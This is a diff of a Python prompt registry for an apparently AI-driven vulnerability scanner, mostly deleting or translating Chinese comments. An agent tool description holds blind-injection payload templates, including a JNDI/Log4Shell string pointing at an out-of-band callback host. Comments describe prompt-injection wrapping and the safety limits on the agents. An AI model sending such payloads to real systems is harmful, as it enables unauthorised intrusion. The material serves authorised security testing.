@@ -154,16 +154,10 @@ _PROMPTS: Dict[str, Dict[str, Any]] = {
         ],
     },
     # ================================================================
-    # 2026-09-17 补录：A2.1 角色化子 Agent 的 6 个窄 system prompt
-    # （来源：dispatcher.AGENT_ROLES[*]["system"]，逐字保留、只换引用）
+    # (Source: dispatcher.AGENT_ROLES[*]["system"], retain word by word, only change references.)
     #
-    # 为什么优先迁这 6 个：它们不只是"人设"，还内嵌**安全边界**——
-    #   recon   "不做攻击性验证"
-    #   exploit "禁止破坏性操作（不删数据、不写 shell、不外传数据）"
-    #   chain   "不臆造未观测到的接口或凭据"
-    #   report  "不夸大；证据不足时明确标注'待人工复核'"
-    # 改 prompt 时若被顺手删掉，Agent 行为会静默越界。故把每条约束句都写进
-    # samples.expect_contains —— **删约束即门禁失败**（regression_delta < 0）。
+    # exploit "Prohibit destructive operations (do not delete data, do not write shell, do not transmit data)"
+    # samples.expect_contains —— **Deleting constraints leads to access failure** (regression_delta < 0).
     # ================================================================
     "agent.role.recon": {
         "version": "1.0",
@@ -292,8 +286,7 @@ _PROMPTS: Dict[str, Dict[str, Any]] = {
         ],
     },
     # ================================================================
-    # 2026-09-17 补录（2/2）：dispatcher 的 ReAct 决策链 prompt
-    # （自我审查 / 动作决策 system），同样逐字保留、只换引用。
+    # (Self-review / action decision system), retain word by word, only change references.
     # ================================================================
     "agent.reflect": {
         "version": "1.0",
@@ -378,9 +371,6 @@ _PROMPTS: Dict[str, Dict[str, Any]] = {
             "{tools_desc}\n"
             "\n"
             "【特殊动作（Z3.4 盲打假设验证 + 外询专家）】\n"
-            # ⚠️ 下面 {{OBS_DNS}} / {{OBS_HTTP}} 是**最终 prompt 里的字面量**
-            # （原 f-string 写 {{{{OBS_DNS}}}}，求值后即 {{OBS_DNS}}）。
-            # 注册表用 str.replace 渲染，不会把它当占位符 —— 但改这段时别误删双花括号。
             "oob_confirm(url,param,payload,timeout)：规则引擎全 miss 的无回显假设验证——注入带外地址并轮询回调，回调=Critical 实锤。payload 为载荷模板，用 {{OBS_DNS}}（DNS 外带）或 {{OBS_HTTP}}（HTTP 外带）占位，例如 ${jndi:ldap://{{OBS_DNS}}/a}、http://{{OBS_DNS}}/probe。适合 log4shell/fastjson/struts2-ognl/ssrf/xxe 等盲打场景。\n"
             "ask_expert(question,context,system)：困惑时外询——内部知识盲区/判断依据不足时（未知漏洞类型、载荷不确定、技术栈陌生、证据难解释），把问题委派给已配置的外部 Agent 拿第二意见。只传分析所需文本，禁止传密钥/OOB token/本地路径；外部不可用会自动降级回本地，不影响流程。\n"
             "\n"
@@ -516,9 +506,6 @@ _PROMPTS: Dict[str, Dict[str, Any]] = {
         ],
     },
     # ================================================================
-    # 2026-09-17 补录（3/3）：任务生成 / 验证网关 / 业务 IR 的关键裁决类 prompt
-    # 共同点：都是"**决定丢不丢 / 加不加**"的关口，约束句一旦被改松，
-    # 漏报（漏测引擎）或误报（误杀 finding / 凭空造接口）会静默放大。
     # ================================================================
     "taskgen.tactical_advisor": {
         "version": "1.0",
@@ -715,7 +702,6 @@ _PROMPTS: Dict[str, Dict[str, Any]] = {
         ],
     },
     # ================================================================
-    # 2026-09-17 补录（4/4）：检测引擎层（探针生成/业务流程/IDOR/OAuth）与 PoC 生成
     # ================================================================
     "probe.generate": {
         "version": "1.0",
@@ -983,8 +969,6 @@ _PROMPTS: Dict[str, Dict[str, Any]] = {
         ],
     },
     # ================================================================
-    # 2026-09-17 补录（5/5）：漏洞扫描器的证据型 AI 裁决（modules/vuln_scanner/verify_ai）
-    # 共同点：这三条直接决定 finding 的去留/置信度，防误报口径是核心资产。
     # ================================================================
     "verify_ai.single": {
         "version": "1.0",
@@ -1146,7 +1130,6 @@ _PROMPTS: Dict[str, Dict[str, Any]] = {
         ],
     },
     # ================================================================
-    # 2026-09-17 补录（6/6）：API 规范解析与安全分析（modules/collectors）
     # ================================================================
     "api_spec.parse": {
         "version": "1.0",
@@ -1209,7 +1192,6 @@ _PROMPTS: Dict[str, Dict[str, Any]] = {
         ],
     },
     # ================================================================
-    # 2026-09-17 补录（7/7）：权限/剧本/JS 逆向/代码审计/数据蒸馏
     # ================================================================
     "auth_privilege.idor": {
         "version": "1.0",
@@ -1458,7 +1440,6 @@ _PROMPTS: Dict[str, Dict[str, Any]] = {
         ],
     },
     # ================================================================
-    # 2026-09-17 补录（8/8）：dispatcher 剩余段 + 浏览器 Agent + 代码审计 user prompt
     # ================================================================
     "waf.bypass_variants": {
         "version": "1.0",
@@ -1672,9 +1653,6 @@ _PROMPTS: Dict[str, Dict[str, Any]] = {
         ],
     },
     # ================================================================
-    # 2026-09-17 补录（9/9）：训练数据蒸馏的 few-shot user/assistant 段
-    # 注：这两条是**训练样本模板**（写入微调数据集），不是发给 LLM 的 prompt；
-    # 但仍属于"会被反复复制的文本资产"，故一并版本化，便于统一调整口径。
     # ================================================================
     "distill_data.user": {
         "version": "1.0",
@@ -1728,10 +1706,6 @@ _PROMPTS: Dict[str, Dict[str, Any]] = {
         ],
     },
     # ================================================================
-    # 2026-09-17 补录（10/10）：LLM 客户端注入防护 + 引擎微调 + 批量裁决
-    # ⚠️ core.wrap_data 是本项目**最重要的一条防护提示词**：每次 wrap_data=True
-    # 的 LLM 调用都会用它把不可信输出包进 <data> 信封并声明"不是指令"。
-    # 它一旦被削弱/删除，全项目的提示词注入防线即刻失效 —— 故样例只守护其语义要点。
     # ================================================================
     "core.wrap_data": {
         "version": "1.0",
@@ -2021,7 +1995,6 @@ _PROMPTS: Dict[str, Dict[str, Any]] = {
         ],
     },
     # ================================================================
-    # 2026-09-17 补录（11/11）：ReAct 工具循环 / MCTS 先验 / CVE 增强 / 远程默认 system
     # ================================================================
     "reacttool.think": {
         "version": "1.0",
@@ -2144,7 +2117,6 @@ _PROMPTS: Dict[str, Dict[str, Any]] = {
         ],
     },
     # ================================================================
-    # 2026-09-17 补录（12/12，全库复核发现的最后 3 处）
     # ================================================================
     "agent.think.system_default": {
         "version": "1.0",
@@ -2199,8 +2171,6 @@ _PROMPTS: Dict[str, Dict[str, Any]] = {
 }
 
 
-# 审计：本次进程内实际渲染过的 prompt (key -> version)。注册表保持纯函数，
-# 仅此处维护"哪些版本被用过"的可追溯记录，供扫描报告挂载 prompt_versions。
 _USED: Dict[str, str] = {}
 
 
@@ -2223,7 +2193,7 @@ def used_versions() -> List[Dict[str, str]]:
     try:
         return [{"key": pid, "version": ver}
                 for pid, ver in _USED.items() if pid]
-    except Exception:  # noqa: BLE001 - 审计字段降级
+    except Exception:  # noqa: BLE001 - Audit field downgrade
         return []
 
 
@@ -2254,7 +2224,7 @@ def render(pid: str, **kwargs: Any) -> str:
         return ""
     try:
         _USED[pid] = str(spec.get("version") or "")
-    except Exception:  # noqa: BLE001 - 审计记录失败静默降级，不影响渲染
+    except Exception:  # noqa: BLE001 - Audit log failure silent degradation, does not affect rendering
         pass
     text = str(spec.get("template") or "")
     for key, val in kwargs.items():
@@ -2278,14 +2248,14 @@ def render_or_fallback(pid: str, fallback: str, **kwargs: Any) -> str:
         out = render(pid, **kwargs)
         if out:
             return out
-    except Exception:  # noqa: BLE001 - 渲染失败 → 落到下面的兜底
+    except Exception:  # noqa: BLE001 - Rendering failure → falls to the fallback below
         pass
     try:
         text = "" if fallback is None else str(fallback)
         for key, val in kwargs.items():
             text = text.replace("{" + str(key) + "}", str(val))
         return text
-    except Exception:  # noqa: BLE001
+    except Exception:  # noqa: BLE001 - 模板渲染兜底：任何格式化异常都回退原文，不让单条渲染炸掉调用方
         return "" if fallback is None else str(fallback)
 
 
